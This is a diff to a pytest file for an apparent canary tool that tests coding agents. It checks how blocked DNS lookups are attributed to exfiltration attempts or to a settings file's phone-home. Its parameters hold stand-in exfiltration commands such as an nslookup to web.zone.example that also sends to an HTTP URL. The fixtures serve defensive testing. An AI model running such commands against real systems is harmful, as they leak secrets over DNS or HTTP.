@@ -595,11 +595,14 @@ def test_an_added_attempt_gets_a_row_and_its_file_a_hash_in_the_scope_line(
 # -- an attempt that needs isolation, and a DNS query -----------------------------
 
 
-def toy_profile(tmp: Path) -> profile.Profile:
-    text = profile_text(tmp).replace(
+def toy_profile_text(tmp: Path) -> str:
+    return profile_text(tmp).replace(
         '"' + (TESTS / "_door_toy.py").as_posix() + '"', '"' + PACK_TOY.as_posix() + '"'
     )
-    (tmp / "profile.toml").write_text(text, encoding="utf-8")
+
+
+def toy_profile(tmp: Path) -> profile.Profile:
+    (tmp / "profile.toml").write_text(toy_profile_text(tmp), encoding="utf-8")
     return profile.load(tmp / "profile.toml")
 
 
@@ -923,6 +926,91 @@ def test_a_dns_query_its_flow_owns_is_not_what_the_check_refused_while_a_call_ra
         assert attempt["refused"] == expected
 
     run_config(path, judge, check)
+
+
+def attempt_file(item: pack.Item) -> str:
+    """item as the attempt file `--pack` reads (docs/canary.md, "Attempt files")."""
+    keys = {
+        "id": item.id,
+        "label": item.label,
+        "technique": item.technique,
+        "action": item.action,
+        "targets": list(item.targets),
+        "form": item.form,
+        "host": item.host,
+        "needs_isolation": item.needs_isolation,
+    }
+    lines = [f"{key} = {json.dumps(value)}" for key, value in keys.items() if value is not None]
+    lines += ["", "[values]", *(f"{k} = {json.dumps(v)}" for k, v in item.values.items())]
+    text = "\n".join(lines) + "\n"
+    assert pack.parse_item(text.encode(), item.id) == item
+    return text
+
+
+BLOCKED_DNS = re.compile(
+    r"^network: blocked direct dns lookup of (\S+) from flow agent \((\d+)x\)$", re.MULTILINE
+)
+
+
+@pytest.mark.parametrize(
+    ("item", "owned"),
+    [
+        pytest.param(plain_item(), True, id="its-zone"),
+        pytest.param(leak_item(), True, id="its-zone-holding-the-key"),
+        pytest.param(
+            dns_item(
+                "dns-plain",
+                "plain.zone.example",
+                "nslookup plain.zone.example",
+                host="other.example",
+            ),
+            False,
+            id="another-zone",
+        ),
+        pytest.param(
+            dns_item(
+                "http-send",
+                "web.zone.example",
+                "nslookup web.zone.example --url http://web.zone.example/in",
+            ),
+            False,
+            id="sends-over-http",
+        ),
+    ],
+)
+def test_a_dns_query_an_attempt_owns_is_not_the_settings_files_phone_home(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    judge: list[str],
+    netns: None,
+    item: pack.Item,
+    owned: bool,
+) -> None:
+    """docs/canary.md, "The coding-agent check": a column does not list as
+    refused phone-home a direct record that belongs to an attempt, as the
+    run does not count it as incomplete ("A direct record that belongs to
+    an attempt"). A DNS query under a DNS-sending attempt's own zone, even
+    one whose name holds the key, is that attempt's send and is not charged
+    to the settings file; a query under no attempt's zone, or a lookup by an
+    attempt that sends over HTTP, is listed as the run names the record."""
+    mine = tmp_path / "mine"
+    mine.mkdir()
+    (mine / f"{item.id}.toml").write_text(attempt_file(item), encoding="utf-8")
+    door = run_door(
+        tmp_path,
+        monkeypatch,
+        judge,
+        [OPEN],
+        profile_body=toy_profile_text(tmp_path),
+        extra_args=["--pack", str(mine)],
+    )
+    assert door.result.exit_code == 1, door.result.output
+    # The run's own record of the query the namespace blocked.
+    [(shown, count)] = BLOCKED_DNS.findall(door.result.stderr)
+    phoned = [x for x in door.result.stdout.splitlines() if x.startswith("refused phone-home")]
+    assert phoned == ([] if owned else [f"refused phone-home in s0.json: dns {shown} ({count}x)"])
+    # The run's incomplete reasons agree: only an unowned record is one.
+    assert ("incomplete" in door.rows["result"][0]) == (not owned)
 
 
 @pytest.mark.parametrize(
